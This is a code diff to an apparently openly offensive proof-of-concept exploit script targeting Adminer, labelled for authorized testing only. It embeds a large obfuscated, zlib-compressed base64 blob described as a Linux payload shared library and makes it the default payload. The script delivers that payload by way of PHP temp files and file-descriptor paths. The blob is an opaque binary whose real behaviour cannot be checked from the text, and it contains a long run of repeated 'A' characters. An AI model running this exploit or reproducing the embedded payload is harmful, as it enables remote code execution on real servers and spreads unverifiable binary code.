@@ -16,6 +16,7 @@ Usage:
 For authorized security testing and education only.
 """
 import argparse
+import base64
 import html
 import os
 import re
@@ -23,6 +24,7 @@ import socketserver
 import sys
 import threading
 import time
+import zlib
 from urllib.parse import urlencode, urlparse, urlunparse
 
 import requests
@@ -44,6 +46,14 @@ FD_CANDIDATES = [6, 5, 11, 15, 7, 8, 9, 10, 12, 13, 14, 16, 4, 3]
 
 SHELL_NAME = "adminer_poc.php"
 MARKER = "ADMINER_POC_OK"
+
+# zlib-compressed base64 of the payload shared library (Linux x86_64).
+# Source: see README.md -> Payload.
+LIB_B64 = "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"
+
+
+def embedded_payload() -> bytes:
+    return zlib.decompress(base64.b64decode(LIB_B64))
 
 
 def opts_for(fd: int) -> str:
@@ -260,19 +270,20 @@ def main() -> int:
     )
     parser.add_argument(
         "--payload",
-        default=os.path.join(os.path.dirname(os.path.abspath(__file__)), "lib.so"),
-        help="path to the payload shared library (default: ./lib.so)",
+        default=None,
+        help="optional external payload shared library (default: embedded lib.so)",
     )
     parser.add_argument("--timeout", type=int, default=12, help="HTTP timeout in seconds")
     args = parser.parse_args()
 
-    if not os.path.isfile(args.payload):
-        print(f"[-] Payload not found: {args.payload}")
-        print("    Build it with: make")
-        return 1
-
-    with open(args.payload, "rb") as f:
-        lib = f.read()
+    if args.payload:
+        if not os.path.isfile(args.payload):
+            print(f"[-] Payload not found: {args.payload}")
+            return 1
+        with open(args.payload, "rb") as f:
+            lib = f.read()
+    else:
+        lib = embedded_payload()
 
     # Ensure the body is over PHP's 16 KB temp-file threshold.
     if len(lib) < 17000:
